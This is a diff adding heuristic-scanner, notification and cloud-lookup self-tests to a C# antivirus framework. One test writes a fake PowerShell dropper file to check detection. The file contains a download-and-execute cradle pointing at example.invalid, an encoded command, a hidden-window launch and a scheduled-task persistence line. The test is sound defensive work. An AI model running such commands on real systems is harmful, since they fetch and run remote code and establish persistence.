@@ -1,7 +1,10 @@
 using System.IO;
 using System.Text;
 using AvFramework.Core;
+using AvFramework.Core.Cloud;
+using AvFramework.Core.Heuristics;
 using AvFramework.Core.Models;
+using AvFramework.Core.Notifications;
 using AvFramework.Core.RealTime;
 
 namespace AvFramework.App;
@@ -184,11 +187,103 @@ internal static class SelfTest
             services.RealTime.ThreatDetected -= Handler;
             Line();
 
+            // 7. 增强引擎：启发式评分 / 通知策略 / 云查杀
+            var heuristicDir = Path.Combine(cwd, "demo-heuristic");
+            if (Directory.Exists(heuristicDir))
+            {
+                Directory.Delete(heuristicDir, true);
+            }
+
+            Directory.CreateDirectory(heuristicDir);
+            var dropperPath = Path.Combine(heuristicDir, "dropper.ps1");
+            File.WriteAllText(dropperPath, string.Join("\n", new[]
+            {
+                "$x = 'SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA'",
+                "IEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')",
+                "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIAAoAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAKQA=",
+                "Start-Process powershell -WindowStyle Hidden",
+                "schtasks /create /tn evil /tr evil.exe /sc onlogon"
+            }));
+            var benignScriptPath = Path.Combine(heuristicDir, "hello.ps1");
+            File.WriteAllText(benignScriptPath, "Write-Host 'hello'\nGet-Date\n");
+
+            var badVerdict = HeuristicScanner.AnalyzeFile(dropperPath);
+            Check("启发式识别混淆脚本", badVerdict.IsSuspicious, badVerdict.Summary);
+
+            var goodVerdict = HeuristicScanner.AnalyzeFile(benignScriptPath);
+            Check("启发式对良性脚本不告警", !goodVerdict.IsSuspicious, $"评分 {goodVerdict.Score}/{goodVerdict.Threshold}");
+
+            var heurScan = await services.Scanner.ScanAsync(new ScanRequest
+            {
+                Kind = ScanTargetKind.File,
+                Paths = new List<string> { dropperPath },
+                ThreadCount = 1
+            });
+            var heurDetection = heurScan.Detections.FirstOrDefault(d => d.Engine == "Heuristic");
+            Check("启发式已接入扫描管线", heurDetection is not null, heurDetection?.RuleId ?? "未命中");
+            Check("启发式结论默认不允许自动隔离",
+                heurDetection is not null && !heurDetection.AutoQuarantineAllowed);
+
+            Check("分析器链装配完整（签名/启发式/云）", services.Analyzers.Count == 3,
+                string.Join(", ", services.Analyzers.Select(a => a.Name)));
+
+            // 通知策略：静默不弹、安静合并。
+            var originalVerbosity = services.NotificationOptions.Verbosity;
+            var originalCoalesce = services.NotificationOptions.CoalesceWindowMs;
+            try
+            {
+                services.Notifications.Reset();
+                services.NotificationOptions.Verbosity = NotificationVerbosity.Silent;
+                var silentDecision = services.Notifications.Decide(new Detection
+                {
+                    FilePath = @"C:\demo\silent.exe",
+                    RuleId = "SELFTEST-SILENT",
+                    RuleName = "自检",
+                    Severity = ThreatSeverity.High,
+                    Engine = "Signature"
+                });
+                Check("静默模式不弹任何通知",
+                    !silentDecision.ShouldNotifyNow && silentDecision.Batch is null, silentDecision.Reason);
+
+                services.Notifications.Reset();
+                services.NotificationOptions.Verbosity = NotificationVerbosity.Quiet;
+                services.NotificationOptions.CoalesceWindowMs = 0;
+                for (var i = 0; i < 3; i++)
+                {
+                    services.Notifications.Decide(new Detection
+                    {
+                        FilePath = @"C:\demo\merged" + i + ".exe",
+                        RuleId = "SELFTEST-MERGED-" + i,
+                        RuleName = "自检规则",
+                        Severity = ThreatSeverity.Medium,
+                        Engine = "Signature"
+                    });
+                }
+
+                var batch = services.Notifications.TryTakeDue();
+                Check("安静模式把多条告警合并为一条",
+                    batch is not null && batch.Items.Count == 3, batch?.Title ?? "无通知");
+            }
+            finally
+            {
+                services.NotificationOptions.Verbosity = originalVerbosity;
+                services.NotificationOptions.CoalesceWindowMs = originalCoalesce;
+                services.Notifications.Reset();
+            }
+
+            // 云查杀：默认未启用/未配置 Key，必须是"安全降级"而不是误判。
+            var cloudProbe = await services.Cloud.CheckAsync(new string('a', 64));
+            Check("云查杀未启用时安全降级",
+                cloudProbe.Status == CloudVerdictStatus.Unavailable, cloudProbe.Message);
+            Line();
+
             Line("演示目录：");
             Line("  " + demoDir);
             Line("  " + realtimeDir);
+            Line("  " + heuristicDir);
             Line();
-            Line("说明：病毒判定目前是签名匹配桩，接口位于 AvFramework.Core.Scanning.IFileAnalyzer。");
+            Line("说明：病毒判定由三层分析器组成——签名匹配（YARA 子集）、启发式评分（可解释规则）、" +
+                 "云查杀（哈希查询，默认关闭）。接口位于 AvFramework.Core.Scanning.IFileAnalyzer。");
         }
         catch (Exception ex)
         {
